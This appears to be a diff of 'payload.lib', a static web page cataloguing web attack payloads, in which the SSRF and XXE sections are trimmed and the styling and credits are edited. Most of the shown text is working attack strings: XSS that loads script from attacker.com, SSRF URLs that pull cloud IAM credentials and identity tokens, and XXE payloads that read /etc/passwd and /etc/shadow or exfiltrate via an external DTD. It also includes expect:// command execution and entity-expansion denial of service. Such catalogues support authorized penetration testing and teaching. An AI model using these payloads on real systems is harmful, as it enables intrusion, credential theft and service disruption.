@@ -19,9 +19,13 @@
     font-size:15px;line-height:1.5;-webkit-font-smoothing:antialiased}
   a{color:var(--blue);text-decoration:none}
   a:hover{text-decoration:underline}
+
+  /* Warning banner */
   .warn{background:linear-gradient(90deg,#3d2c00,#241a00);border-bottom:1px solid #6b4f00;
     color:#f0d67a;font-size:12.5px;padding:8px 16px;text-align:center;font-family:var(--mono)}
   .warn b{color:#ffd75e}
+
+  /* Header */
   header{position:sticky;top:0;z-index:30;background:rgba(13,17,23,.92);
     backdrop-filter:blur(8px);border-bottom:1px solid var(--border);padding:14px 18px}
   .head-row{display:flex;align-items:center;gap:14px;max-width:1200px;margin:0 auto;flex-wrap:wrap}
@@ -36,12 +40,17 @@
   .search-wrap .ic{position:absolute;left:11px;top:50%;transform:translateY(-50%);color:var(--muted-2);font-size:14px}
   .count{font-family:var(--mono);font-size:12px;color:var(--muted);white-space:nowrap}
   .count b{color:var(--accent)}
+
+  /* Download button (new) */
   .dl-btn{background:var(--accent-dim);border:1px solid var(--accent);color:#fff;
     font-family:var(--mono);font-size:12px;padding:8px 12px;border-radius:8px;cursor:pointer;
     white-space:nowrap;transition:.12s;display:inline-flex;align-items:center;gap:6px}
   .dl-btn:hover{background:var(--accent);border-color:var(--accent);color:#fff}
   .dl-btn:active{transform:translateY(1px)}
-  .layout{display:grid;grid-template-columns:230px 1fr;gap:0;max-width:1200px;margin:0 auto;align-items:start}
+
+  /* Layout */
+  .layout{display:grid;grid-template-columns:230px 1fr;gap:0;max-width:1200px;margin:0 auto;
+    align-items:start}
   nav.side{position:sticky;top:74px;align-self:start;padding:18px 10px 40px;
     border-right:1px solid var(--border-soft);max-height:calc(100vh - 74px);overflow-y:auto}
   nav.side .lbl{font-size:11px;text-transform:uppercase;letter-spacing:.09em;color:var(--muted-2);
@@ -52,12 +61,14 @@
   nav.side a .n{font-family:var(--mono);font-size:11px;color:var(--muted-2);background:var(--border-soft);
     padding:1px 7px;border-radius:20px}
   main{padding:22px 18px 80px;min-width:0}
+
   section.cat{margin-bottom:34px;scroll-margin-top:80px}
   .cat-head{display:flex;align-items:center;gap:10px;margin:0 0 4px;padding-bottom:8px;
     border-bottom:1px solid var(--border-soft)}
   .cat-head .bar{width:4px;height:20px;border-radius:2px;background:var(--c,var(--accent))}
   .cat-head h2{margin:0;font-size:18px;font-weight:600}
   .cat-head .cnt{font-family:var(--mono);font-size:12px;color:var(--muted-2)}
+
   .cards{display:grid;grid-template-columns:repeat(auto-fill,minmax(340px,1fr));gap:12px;margin-top:14px}
   .card{background:var(--panel);border:1px solid var(--border);border-left:3px solid var(--c,var(--accent));
     border-radius:8px;padding:12px 12px 10px;display:flex;flex-direction:column;min-width:0}
@@ -72,18 +83,24 @@
   pre.code{margin:0 0 8px;background:var(--code-bg);border:1px solid var(--border-soft);border-radius:6px;
     padding:9px 10px;overflow-x:auto;font-family:var(--mono);font-size:12.5px;line-height:1.55;
     color:#c9d1d9;white-space:pre-wrap;word-break:break-word}
+  .tok-tag{color:#7ee787}.tok-str{color:#a5d6ff}.tok-var{color:#ffa657}.tok-kw{color:#ff7b72}.tok-com{color:#8b949e}
   .desc{color:var(--muted);font-size:12.5px;margin-top:auto}
+
   .empty{color:var(--muted);font-family:var(--mono);padding:40px 0;text-align:center}
+
   footer{border-top:1px solid var(--border);padding:22px 18px 40px;color:var(--muted);
     font-size:12.5px;max-width:1200px;margin:0 auto;line-height:1.7}
   footer .mono{font-family:var(--mono)}
   footer strong{color:var(--amber)}
+
   .toast{position:fixed;bottom:20px;left:50%;transform:translateX(-50%) translateY(20px);
     background:var(--accent-dim);color:#fff;font-family:var(--mono);font-size:13px;padding:9px 16px;
     border-radius:8px;border:1px solid var(--accent);opacity:0;pointer-events:none;transition:.2s;z-index:50}
   .toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+
   .menu-btn{display:none;background:var(--panel);border:1px solid var(--border);color:var(--text);
     border-radius:8px;padding:8px 11px;font-family:var(--mono);font-size:13px;cursor:pointer}
+
   @media(max-width:820px){
     .layout{grid-template-columns:1fr}
     nav.side{position:fixed;top:0;left:0;bottom:0;width:250px;z-index:40;background:var(--panel-2);
@@ -141,8 +158,8 @@
 <footer>
   <p class="mono">payload.lib &mdash; a static, client-side reference. No tracking, no backend, no external requests.</p>
   <p>Payload catalog structure and content inspired by
-    <a href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener">PayloadsAllTheThings</a>,
-    the PortSwigger Web Security Academy cheat sheets, OWASP, and HackTricks.</p>
+    <a href="https://github.com/swisskyrepo/PayloadsAllTheThings" target="_blank" rel="noopener">PayloadsAllTheThings</a>
+    and other public offensive-security references (OWASP, PortSwigger, HackTricks).</p>
   <p><strong>For educational and authorized security testing only.</strong> The author assumes no liability for misuse.
     Test only what you are permitted to test.</p>
 </footer>
@@ -293,7 +310,7 @@ const PAYLOADS = [
 {"id":117,"category":"Cross-Site Scripting (XSS)","subcategory":"Uppercase script","payload":"%3CSCRIPT%3Ealert%281%29%3C%2FSCRIPT%3E","description":"Case bypass on tag names."},
 {"id":118,"category":"Cross-Site Scripting (XSS)","subcategory":"Random-case script","payload":"%3CScRiPt%3Ealert%281%29%3C%2FScRiPt%3E","description":"Random-case script tag."},
 {"id":119,"category":"Cross-Site Scripting (XSS)","subcategory":"External script src (proto-relative)","payload":"%3Cscript%20src%3D%2F%2fattacker.com%2Fxss.js%3E%3C%2Fscript%3E","description":"Loads a remote XSS script (protocol-relative)."},
-{"id":120,"category":"Cross-Site Scripting (XSS)","subcategory":"External script src http","payload":"%3Cscript%20src%3Dhttp%3A%2F%2Fattacker.com%2Fxss.js%3E%3C%2Fscript%3E","description":"Loads a remote XSS script over http."},
+{"id":120,"category":"Cross-Site Scripting (XSS)","subcategory":"External script src http","payload":"%3Cscript%20src%3Dhttp%3A%2F%2fattacker.com%2Fxss.js%3E%3C%2Fscript%3E","description":"Loads a remote XSS script over http."},
 {"id":121,"category":"Cross-Site Scripting (XSS)","subcategory":"atob eval","payload":"%3Cscript%3Eeval%28atob%28%27YWxlcnQoMSk%3D%27%29%29%3C%2Fscript%3E","description":"Base64-decoded eval() to evade filters."},
 {"id":122,"category":"Cross-Site Scripting (XSS)","subcategory":"fromCharCode eval","payload":"%3Cscript%3Eeval%28String.fromCharCode%2897%2c108%2c101%2c114%2c116%2c40%2c49%2c41%29%29%3C%2Fscript%3E","description":"fromCharCode obfuscated alert(1)."},
 {"id":123,"category":"Cross-Site Scripting (XSS)","subcategory":"fromCharCode XSS","payload":"%3Cscript%3Ealert%28String.fromCharCode%2888%2c83%2c83%29%29%3C%2Fscript%3E","description":"alert('XSS') via fromCharCode."},
@@ -620,381 +637,56 @@ const PAYLOADS = [
 /* ============================================================
    SERVER-SIDE REQUEST FORGERY (SSRF)
    ============================================================ */
-{"id":435,"category":"Server-Side Request Forgery (SSRF)","subcategory":"AWS metadata - raw","payload":"http://169.254.169.254/latest/meta-data/","description":"AWS EC2 IMDSv1 metadata; enumerate paths like /iam/security-credentials/."},
-{"id":436,"category":"Server-Side Request Forgery (SSRF)","subcategory":"AWS metadata - URL-encoded","payload":"http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F","description":"URL-encoded AWS metadata endpoint to bypass naive keyword filters."},
-{"id":437,"category":"Server-Side Request Forgery (SSRF)","subcategory":"AWS metadata - IAM creds","payload":"http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE","description":"Fetch IAM role name, then retrieve temporary AccessKeyId/SecretAccessKey/Token."},
-{"id":438,"category":"Server-Side Request Forgery (SSRF)","subcategory":"GCP metadata - raw","payload":"http://metadata.google.internal/computeMetadata/v1/","description":"GCP metadata endpoint; add Metadata-Flavor: Google header in most cases."},
-{"id":439,"category":"Server-Side Request Forgery (SSRF)","subcategory":"GCP metadata - URL-encoded","payload":"http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1%2F","description":"URL-encoded GCP metadata URL."},
-{"id":440,"category":"Server-Side Request Forgery (SSRF)","subcategory":"GCP metadata - 169.254 alias","payload":"http://169.254.169.254/computeMetadata/v1/","description":"GCP metadata via the link-local IP alias (some filters only block the hostname)."},
-{"id":441,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Azure metadata - raw","payload":"http://169.254.169.254/metadata/instance?api-version=2020-09-01","description":"Azure Instance Metadata Service; requires Metadata: true header."},
-{"id":442,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Azure metadata - URL-encoded","payload":"http%3A%2F%2F169.254.169.254%2Fmetadata%2Finstance%3Fapi-version%3D2020-09-01","description":"URL-encoded Azure IMDS URL."},
-{"id":443,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Azure metadata - identity token","payload":"http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/","description":"Fetch a managed identity token for Azure Resource Manager."},
-{"id":444,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Localhost - raw","payload":"http://127.0.0.1/admin","description":"Reach internal admin panels bound to loopback."},
-{"id":445,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Localhost - URL-encoded","payload":"http%3A%2F%2F127.0.0.1%2Fadmin","description":"URL-encoded loopback admin URL."},
-{"id":446,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Localhost - localhost literal","payload":"http://localhost/admin","description":"Hostname form of loopback; often treated differently from 127.0.0.1 by filters."},
-{"id":447,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Localhost - IPv6 loopback","payload":"http://[::1]:8080/admin","description":"IPv6 loopback; frequently missed by IPv4-only blocklists."},
-{"id":448,"category":"Server-Side Request Forgery (SSRF)","subcategory":"127.0.0.1 - decimal","payload":"http://2130706433/admin","description":"127.0.0.1 as a decimal integer; bypasses dotted-quad string filters."},
-{"id":449,"category":"Server-Side Request Forgery (SSRF)","subcategory":"127.0.0.1 - hex","payload":"http://0x7f000001/admin","description":"Hexadecimal representation of 127.0.0.1."},
-{"id":450,"category":"Server-Side Request Forgery (SSRF)","subcategory":"127.0.0.1 - octal","payload":"http://0177.0.0.1/admin","description":"Octal representation of 127.0.0.1."},
-{"id":451,"category":"Server-Side Request Forgery (SSRF)","subcategory":"127.0.0.1 - short form","payload":"http://127.1/admin","description":"Shortened loopback; often accepted while full form is blocked."},
-{"id":452,"category":"Server-Side Request Forgery (SSRF)","subcategory":"127.0.0.1 - URL-encoded","payload":"http%3A%2F%2F127.1%2Fadmin","description":"URL-encoded short-form loopback."},
-{"id":453,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Internal IP - 192.168","payload":"http://192.168.0.1:8080/admin","description":"Reach a typical RFC1918 internal service; sweep octets with Intruder."},
-{"id":454,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Internal IP - 10.x","payload":"http://10.0.0.1:8080/admin","description":"Reach internal 10.0.0.0/8 services."},
-{"id":455,"category":"Server-Side Request Forgery (SSRF)","subcategory":"0.0.0.0","payload":"http://0.0.0.0:8080/admin","description":"0.0.0.0 often routes to localhost or exposes services bound to all interfaces."},
-{"id":456,"category":"Server-Side Request Forgery (SSRF)","subcategory":"file scheme - raw","payload":"file:///etc/passwd","description":"Local file read where the fetcher permits file:// URLs."},
-{"id":457,"category":"Server-Side Request Forgery (SSRF)","subcategory":"file scheme - URL-encoded","payload":"file%3A%2F%2F%2Fetc%2Fpasswd","description":"URL-encoded file:// scheme."},
-{"id":458,"category":"Server-Side Request Forgery (SSRF)","subcategory":"file scheme - Windows","payload":"file:///c:/windows/win.ini","description":"Windows file:// target for confirmation."},
-{"id":459,"category":"Server-Side Request Forgery (SSRF)","subcategory":"gopher - raw","payload":"gopher://127.0.0.1:6379/_INFO","description":"Gopher can speak raw TCP to internal Redis/other services."},
-{"id":460,"category":"Server-Side Request Forgery (SSRF)","subcategory":"gopher - URL-encoded","payload":"gopher%3A%2F%2F127.0.0.1%3A6379%2F_INFO","description":"URL-encoded gopher:// probe."},
-{"id":461,"category":"Server-Side Request Forgery (SSRF)","subcategory":"dict - raw","payload":"dict://127.0.0.1:11211/stat","description":"Interact with memcached/Redis via dict:// line protocol."},
-{"id":462,"category":"Server-Side Request Forgery (SSRF)","subcategory":"dict - URL-encoded","payload":"dict%3A%2F%2F127.0.0.1%3A11211%2Fstat","description":"URL-encoded dict:// probe."},
-{"id":463,"category":"Server-Side Request Forgery (SSRF)","subcategory":"DNS alias (nip.io)","payload":"http://127.0.0.1.nip.io/admin","description":"Wildcard DNS resolves any subdomain to the embedded IP, bypassing hostname blocklists."},
-{"id":464,"category":"Server-Side Request Forgery (SSRF)","subcategory":"DNS rebinding","payload":"http://make-127-0-0-1-rebind.1u.ms/admin","description":"First resolution passes whitelist; second resolves to 127.0.0.1. Use a rebinding service."},
-{"id":465,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - credentials @","payload":"https://expected-host:fakepassword@evil-host","description":"Validator sees expected-host; the HTTP client connects to evil-host."},
-{"id":466,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - credentials @ (encoded)","payload":"https%3A%2F%2Fexpected-host%3Afakepassword%40evil-host","description":"URL-encoded @ to dodge string-matching validators."},
-{"id":467,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - fragment","payload":"https://evil-host#expected-host","description":"Fragment trick: validator sees expected-host in the URL string."},
-{"id":468,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - subdomain","payload":"https://expected-host.evil-host","description":"If validation only checks that expected-host appears somewhere, this passes and resolves to evil-host."},
-{"id":469,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - encoded @","payload":"https://expected-host%40evil-host","description":"Encoded '@' can be decoded by the validator but treated as a delimiter by the client."},
-{"id":470,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Whitelist bypass - backslash","payload":"http://127.1.1.1:80\\@127.2.2.2:80/","description":"URL parser discrepancy: some parsers treat the backslash differently from the HTTP client."},
-{"id":471,"category":"Server-Side Request Forgery (SSRF)","subcategory":"PHP filter_var bypass","payload":"0://evil.com:80;http://google.com:80/","description":"Known FILTER_VALIDATE_URL bypass in older PHP versions."},
-{"id":472,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Redirect loop oracle","payload":"http://ATTACKER-REDIRECTOR/redir?count=0","description":"SSRF to an attacker redirector that walks 301→305 then redirects to 169.254.169.254, dumping the response buffer when egress is filtered."},
-{"id":473,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Blind - Referer collaborator","payload":"Referer: https://YOUR-COLLABORATOR-ID.oastify.com","description":"Inject a Collaborator URL into the Referer header; a DNS/HTTP hit confirms blind SSRF."},
-{"id":474,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Blind - X-Forwarded-Host","payload":"X-Forwarded-Host: 169.254.169.254","description":"Headers interpreted as upstream hosts can trigger server-side fetches to metadata endpoints."},
-{"id":475,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Blind - X-Forwarded-For","payload":"X-Forwarded-For: 127.0.0.1","description":"Spoofed client IP that some apps use to construct upstream URLs."},
-{"id":476,"category":"Server-Side Request Forgery (SSRF)","subcategory":"PDF/Markdown renderer - iframe","payload":"<iframe src=\"http://localhost:5000/admin\"></iframe>","description":"When user HTML/Markdown is rendered to PDF server-side, iframes reach internal services."},
-{"id":477,"category":"Server-Side Request Forgery (SSRF)","subcategory":"PDF renderer - file scheme","payload":"<iframe src=\"file:///etc/passwd\"></iframe>","description":"Some HTML-to-PDF renderers honor file:// in embedded iframes."},
-{"id":478,"category":"Server-Side Request Forgery (SSRF)","subcategory":"PHP expect:// (SSRF context)","payload":"expect://id","description":"PHP expect:// wrapper may exist in SSRF contexts even without full LFI."},
-{"id":479,"category":"Server-Side Request Forgery (SSRF)","subcategory":"file scheme - with null","payload":"file:///etc/passwd%00.png","description":"Trailing null to bypass extension-appending fetchers."},
+{"id":435,"category":"Server-Side Request Forgery (SSRF)","subcategory":"AWS metadata","payload":"http://169.254.169.254/latest/meta-data/","description":"Cloud instance metadata endpoint (IAM creds, etc.)."},
+{"id":436,"category":"Server-Side Request Forgery (SSRF)","subcategory":"Localhost admin","payload":"http://127.0.0.1:8080/admin","description":"Reach internal-only services bound to loopback."},
+{"id":437,"category":"Server-Side Request Forgery (SSRF)","subcategory":"file scheme","payload":"file:///etc/passwd","description":"Local file read via file:// where the fetcher allows it."},
+{"id":438,"category":"Server-Side Request Forgery (SSRF)","subcategory":"gopher smuggling","payload":"gopher://localhost:8080/_GET /admin HTTP/1.0%0d%0a","description":"Smuggle raw bytes to internal services via gopher."},
+{"id":439,"category":"Server-Side Request Forgery (SSRF)","subcategory":"dict scheme","payload":"dict://localhost:11211/stat","description":"Interact with memcached/other line protocols via dict://."},
 
 /* ============================================================
    XML EXTERNAL ENTITY (XXE)
    ============================================================ */
-{"id":480,"category":"XML External Entity (XXE)","subcategory":"Classic file read - raw","payload":"<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"file:///etc/passwd\">]><root>&test;<\/root>","description":"In-band XXE reading a local file into the response body."},
-{"id":481,"category":"XML External Entity (XXE)","subcategory":"Classic file read - URL-encoded","payload":"%3C%3Fxml%20version%3D%221.0%22%20encoding%3D%22UTF-8%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20test%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fpasswd%22%3E%5D%3E%3Croot%3E%26test%3B%3C%2Froot%3E","description":"URL-encoded in-band XXE payload."},
-{"id":482,"category":"XML External Entity (XXE)","subcategory":"Classic - hostname","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/hostname\">]><root>&xxe;<\/root>","description":"Small reliable file for quick confirmation."},
-{"id":483,"category":"XML External Entity (XXE)","subcategory":"Classic - shadow","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/shadow\">]><root>&xxe;<\/root>","description":"Read /etc/shadow (permissions permitting)."},
-{"id":484,"category":"XML External Entity (XXE)","subcategory":"Classic - URL-encoded hostname","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fhostname%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E","description":"URL-encoded hostname read."},
-{"id":485,"category":"XML External Entity (XXE)","subcategory":"Windows - win.ini","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///c:/windows/win.ini\">]><root>&xxe;<\/root>","description":"Windows confirmation target."},
-{"id":486,"category":"XML External Entity (XXE)","subcategory":"Windows - encoded","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20xxe%20SYSTEM%20%22file%3A%2F%2F%2Fc%3A%2Fwindows%2Fwin.ini%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E","description":"URL-encoded Windows LFI."},
-{"id":487,"category":"XML External Entity (XXE)","subcategory":"OOB - DNS/HTTP collaborator","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://YOUR-COLLABORATOR-ID.oastify.com\">]><root>&xxe;<\/root>","description":"Blind XXE confirmation via Collaborator DNS/HTTP hit."},
-{"id":488,"category":"XML External Entity (XXE)","subcategory":"OOB - parameter entity","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % xxe SYSTEM \"http://YOUR-COLLABORATOR-ID.oastify.com\"> %xxe;]><root></root>","description":"Parameter-entity OOB when regular entities are blocked."},
-{"id":489,"category":"XML External Entity (XXE)","subcategory":"OOB - encoded parameter entity","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20%25%20xxe%20SYSTEM%20%22http%3A%2F%2FYOUR-COLLABORATOR-ID.oastify.com%22%3E%20%25xxe%3B%5D%3E%3Croot%3E%3C%2Froot%3E","description":"URL-encoded parameter-entity OOB."},
-{"id":490,"category":"XML External Entity (XXE)","subcategory":"External DTD - exfiltration host","payload":"<!ENTITY % file SYSTEM \"file:///etc/hostname\"><!ENTITY % eval \"<!ENTITY % exfiltrate SYSTEM 'http://YOUR-IP:8080/test?x=%file;'>\">%eval;%exfiltrate;","description":"Place in malicious.dtd on your server; target fetches it via <!ENTITY % xxe SYSTEM \"http://YOUR-IP:8080/malicious.dtd\">."},
-{"id":491,"category":"XML External Entity (XXE)","subcategory":"External DTD - trigger request","payload":"<?xml version=\"1.0\"?><!DOCTYPE foo [<!ENTITY % xxe SYSTEM \"http://YOUR-IP:8080/malicious.dtd\"> %xxe; %c;]><foo></foo>","description":"Request-side XML that loads the external exfiltration DTD."},
-{"id":492,"category":"XML External Entity (XXE)","subcategory":"External DTD - encoded trigger","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20foo%20%5B%3C%21ENTITY%20%25%20xxe%20SYSTEM%20%22http%3A%2F%2FYOUR-IP%3A8080%2Fmalicious.dtd%22%3E%20%25xxe%3B%20%25c%3B%5D%3E%3Cfoo%3E%3C%2Ffoo%3E","description":"URL-encoded external DTD trigger."},
-{"id":493,"category":"XML External Entity (XXE)","subcategory":"Error-based - local DTD","payload":"<!ENTITY % file SYSTEM \"file:///etc/hostname\"><!ENTITY % eval \"<!ENTITY % error SYSTEM 'file:///invalid/%file;'>\">%eval;%error;","description":"External DTD that causes a file-not-found error containing the file content (requires verbose parser errors)."},
-{"id":494,"category":"XML External Entity (XXE)","subcategory":"Error-based - encoded","payload":"%3C%21ENTITY%20%25%20file%20SYSTEM%20%22file%3A%2F%2F%2Fetc%2Fhostname%22%3E%3C%21ENTITY%20%25%20eval%20%22%3C%21ENTITY%20%25%20error%20SYSTEM%20%27file%3A%2F%2F%2Finvalid%2F%25file%3B%27%3E%22%3E%25eval%3B%25error%3B","description":"URL-encoded error-based DTD."},
-{"id":495,"category":"XML External Entity (XXE)","subcategory":"XInclude - file read","payload":"<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/hostname\"/></foo>","description":"Works when you can inject into a data element but cannot add a DOCTYPE."},
-{"id":496,"category":"XML External Entity (XXE)","subcategory":"XInclude - SSRF","payload":"<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"http://YOUR-COLLABORATOR-ID.oastify.com\"/></foo>","description":"XInclude triggering an outbound SSRF request."},
-{"id":497,"category":"XML External Entity (XXE)","subcategory":"XInclude - encoded","payload":"%3Cfoo%20xmlns%3Axi%3D%22http%3A%2F%2Fwww.w3.org%2F2001%2FXInclude%22%3E%3Cxi%3Ainclude%20parse%3D%22text%22%20href%3D%22file%3A%2F%2F%2Fetc%2Fhostname%22%2F%3E%3C%2Ffoo%3E","description":"URL-encoded XInclude file read."},
-{"id":498,"category":"XML External Entity (XXE)","subcategory":"SVG upload - file read","payload":"<?xml version=\"1.0\"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM \"file:///etc/hostname\">]><svg xmlns=\"http://www.w3.org/2000/svg\" width=\"128\" height=\"128\"><text x=\"0\" y=\"16\">&xxe;<\/text><\/svg>","description":"Malicious SVG leaks file content into the rendered image text."},
-{"id":499,"category":"XML External Entity (XXE)","subcategory":"SVG upload - SSRF","payload":"<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" width=\"300\" height=\"200\"><image xlink:href=\"http://YOUR-COLLABORATOR-ID.oastify.com\"/><\/svg>","description":"SVG that causes the parser to fetch a remote URL (SSRF)."},
-{"id":500,"category":"XML External Entity (XXE)","subcategory":"SVG upload - expect RCE","payload":"<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\" width=\"300\" height=\"200\"><image xlink:href=\"expect://id\"/><\/svg>","description":"PHP expect:// wrapper for command execution via SVG parsing."},
-{"id":501,"category":"XML External Entity (XXE)","subcategory":"Billion laughs / DoS","payload":"<?xml version=\"1.0\"?><!DOCTYPE lolz [<!ENTITY lol \"lol\"><!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\"><!ENTITY lol3 \"&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;\">]><lolz>&lol3;<\/lolz>","description":"Recursive entity expansion causes memory/CPU exhaustion (DoS - lab use only)."},
-{"id":502,"category":"XML External Entity (XXE)","subcategory":"Billion laughs - encoded","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20lolz%20%5B%3C%21ENTITY%20lol%20%22lol%22%3E%3C%21ENTITY%20lol2%20%22%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%26lol%3B%22%3E%5D%3E%3Clolz%3E%26lol2%3B%3C%2Flolz%3E","description":"URL-encoded billion laughs."},
-{"id":503,"category":"XML External Entity (XXE)","subcategory":"XXE to SSRF - internal service","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"http://127.0.0.1:8080/admin\">]><root>&xxe;<\/root>","description":"Use XXE to force a request to an internal admin panel and reflect its response."},
-{"id":504,"category":"XML External Entity (XXE)","subcategory":"XXE to SSRF - encoded","payload":"%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20xxe%20SYSTEM%20%22http%3A%2F%2F127.0.0.1%3A8080%2Fadmin%22%3E%5D%3E%3Croot%3E%26xxe%3B%3C%2Froot%3E","description":"URL-encoded XXE-to-SSRF payload."},
-{"id":505,"category":"XML External Entity (XXE)","subcategory":"php filter wrapper","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=index.php\">]><root>&xxe;<\/root>","description":"Read PHP source as base64 (avoids XML special-character breakage)."},
-{"id":506,"category":"XML External Entity (XXE)","subcategory":"Local DTD - discover","payload":"<!DOCTYPE foo [<!ENTITY % local_dtd SYSTEM \"file:///usr/share/yelp/dtd/docbookx.dtd\"> %local_dtd;]>","description":"Probe for a local DTD on disk; a non-FileNotFound response indicates it exists."},
-{"id":507,"category":"XML External Entity (XXE)","subcategory":"Local DTD - error exfil","payload":"<!DOCTYPE foo [<!ENTITY % local_dtd SYSTEM \"file:///usr/share/yelp/dtd/docbookx.dtd\"><!ENTITY % ISOamso ' <!ENTITY % file SYSTEM \"file:///etc/hostname\"><!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>\"> %eval; %error; '> %local_dtd;]>","description":"Redefines an entity inside a known local DTD to achieve error-based file disclosure when external DTDs are blocked."},
-{"id":508,"category":"XML External Entity (XXE)","subcategory":"Encoded &amp; probe","payload":"%26xxe;","description":"URL-encoded ampersand to inject an entity reference; a parser error mentioning entity/DOCTYPE indicates an XXE surface."},
-{"id":509,"category":"XML External Entity (XXE)","subcategory":"CSV-to-XXE hybrid","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;<\/root>","description":"Drop into a CSV cell that a parser wraps into XML later."},
+{"id":440,"category":"XML External Entity (XXE)","subcategory":"Classic file read","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"file:///etc/passwd\">]><root>&test;<\/root>","description":"In-band XXE reading a local file into the response."},
+{"id":441,"category":"XML External Entity (XXE)","subcategory":"OOB parameter entity","payload":"<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY % remote SYSTEM \"http://attacker.com/xxe.dtd\">%remote;]>","description":"Loads an external DTD for out-of-band / blind exfiltration."},
+{"id":442,"category":"XML External Entity (XXE)","subcategory":"Billion Laughs (DoS)","payload":"<!ENTITY lol \"lol\"><!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\">","description":"Entity-expansion denial of service (lab use only)."},
+{"id":443,"category":"XML External Entity (XXE)","subcategory":"Classic (encoded)","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20test%20SYSTEM%20%22file%3a%2f%2f%2fetc%2fpasswd%22%3e%5d%3e%3croot%3e%26test%3b%3c%2froot%3e","description":"URL-encoded in-band XXE reading /etc/passwd."},
+{"id":444,"category":"XML External Entity (XXE)","subcategory":"Classic + null","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20test%20SYSTEM%20%22file%3a%2f%2f%2fetc%2fpasswd%22%3e%5d%3e%3croot%3e%26test%3b%3c%2froot%3e%00","description":"Encoded XXE with trailing null byte."},
+{"id":445,"category":"XML External Entity (XXE)","subcategory":"Shadow file","payload":"%3c%3fxml%20version%3d%221.0%22%3f%3e%3c%21DOCTYPE%20root%20%5b%3c%21ENTITY%20test%20SYSTEM%20%22file%3a%2f%2f%2fetc%2fshadow%22%3e%5d%3e%3croot%3e%26test%3b%3c%2froot%3e","description":"XXE targeting /etc/shadow."},
